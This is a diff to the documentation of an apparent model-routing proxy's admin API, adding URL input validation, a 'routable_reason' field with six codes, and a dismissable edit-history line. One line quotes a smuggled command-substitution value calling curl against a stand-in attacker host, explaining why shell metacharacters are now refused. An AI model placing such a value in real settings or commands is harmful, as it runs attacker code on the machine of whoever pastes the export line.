@@ -276,6 +276,16 @@ Gotify URL). A path, a port, an IP literal and a trailing slash are all still ac
 work today; blank still means "use the address this page was browsed as", and is how the setting gets
 turned back off without a restart.
 
+Whitespace, quotes and shell metacharacters are refused at the write as well (#1008). #780's rule only
+asked whether the value *names an address*, and `http://router.example/$(curl https://evil.example/x)`
+does; #952 then found that the Claude Code card writes `export ANTHROPIC_BASE_URL=<public_url>` with
+nothing around the value, so that path is an assignment plus a command and the reader who pastes it is
+whoever owns a key, not the administrator who typed the setting. Closing the printing door left the
+writing door open — the value still stored, still exported in the config document, and still shown on
+the Settings page as though it worked. The check is the one set both earlier doors use,
+`proxy/ssrf.URL_SHELL_UNSAFE`, so the three cannot drift, and no address a deployment needs is refused:
+scheme, host, port, path, trailing slash, IP literal and the IPv6 bracket form all pass.
+
 **`log_level` names a level, and saving it changes the running process** (#781). Python has five —
 `DEBUG`, `INFO`, `WARNING`, `ERROR`, `CRITICAL`, accepted in any case and stored upper-case — and
 anything else is refused instead of being read as the default: `{"log_level": "banana"}` used to answer
@@ -474,7 +484,7 @@ The response is a `ServerCreated` — the server plus two **shown-once** secrets
   "node_type": "auto", "max_concurrent": 4, "share_scope": "owner",
   "share_windows": [], "share_windows_now": true,
   "online": false, "enabled": true, "deleted": false,
-  "model_count": 0, "routable": false,
+  "model_count": 0, "routable": false, "routable_reason": "link_down",
   "model_access_mode": "blocklist", "model_selection": [],
   "single_model_mode": false, "single_model_inferred": false, "single_model_evidence": null,
   "residency_enabled": false,
@@ -527,6 +537,27 @@ its `status` is `degraded`, and **so is a tunnel server marked `degraded`** — 
 through a live tunnel and marks an engine that stopped answering behind it (#556). `routable`
 already folds both modes in, so it is the single field an agent should poll: a row with
 `online: true` and `routable: false` is a machine whose link is up and whose engine is not.
+
+**While `routable` is false, read `routable_reason`** (#934). It is the first rule the request path
+would decline this machine on, one of six codes, and `null` when the row routes something:
+
+| `routable_reason` | The half that is false | Where it comes from |
+|---|---|---|
+| `owner_parked` | its owner's account is deactivated or tombstoned | #292, `owner_active: false` |
+| `disabled` | the manual switch is off | #33, `enabled: false` (read `disabled_by_guard` next: #277/#289) |
+| `degraded` | the health loop marked the engine unreachable | #556/#121, `status: "degraded"` |
+| `link_down` | no tunnel agent is connected | #245, `online: false` on a `tunnel` row |
+| `no_available_model` | nothing it advertises is routable | #99, `model_count: 0` |
+| `deleted` | the row is a tombstone | #88, `deleted: true` |
+
+One code, not the list of everything wrong: the question is what to fix first, and the rest stay
+readable as the fields above. It is the same order eligibility declines a candidate in
+(`proxy/eligibility.py::liveness_reason`), so the reason on the row and the gate that excluded the
+machine from routing are one function — which is the point. Before #934 the row carried only the
+conjunction, and a server reading `status: online`, `online: true`, `model_count: 1`,
+`routable: false`, `guard_reason: null` was reported as a lost tunnel: its switch had been off since
+2026-11-24, and its `last_seen_at` had not moved since that boot because a disabled server is never
+probed, which is the separate question #937 is holding.
 
 `GET /admin/api/v1/servers` lists everything (query `?deleted=active|deleted|all`). **The default is
 `all`** (`admin/servers.py:237`), so tombstoned servers are in the response unless you ask for `active`;
@@ -636,7 +667,9 @@ settings form, and a `POST /admin/api/v1/config` entry:
   did it, when, what (`"max concurrent 8 to 3"`, `"hid 2 model(s): …"`) and which surface wrote it
   (#285: `rest`, `web`, `config_import` — required on the write, so no row is anonymous), read back
   through `GET /servers/{id}/edits` above and printed as the newest line on the owner's server card,
-  which links to the panel's own history page for the whole trail (#285). Revocation, disable, a
+  which links to the panel's own history page for the whole trail (#285). That card line is
+  dismissable (#978) — `POST /servers/{id}/edits/dismiss`, owner only, stamps a cutoff the card reads
+  — and a dismiss changes nothing this door returns: every row is still there and still listed. Revocation, disable, a
   forced `refresh`, a name roll and delete write a row too — those are levers an owner cannot see
   any other way. The actor's username is copied into the row, so renaming or deleting that
   account later cannot rewrite history, and nothing secret is stored: no engine URL credential, no
@@ -1573,7 +1606,8 @@ excludes a direct one** (#556). Until that fix, a tunnel row's liveness was read
 connection alone, so a machine the badge already called unreachable kept taking traffic: one host
 on this fleet was dispatched 204 requests in 24 h and failed all 204 of them, with no refusal row
 naming it. `online` and `routable` now disagree in exactly that situation — the link is up, the
-engine behind it is not.
+engine behind it is not — and `routable_reason` names it as `degraded` rather than leaving the reader
+to tell that apart from a dead link (#934).
 
 **What the window looks like from the outside.** Until the badge flips, a dead direct server is
 still eligible and requests sent to it fail as ordinary upstream/transport errors — visible
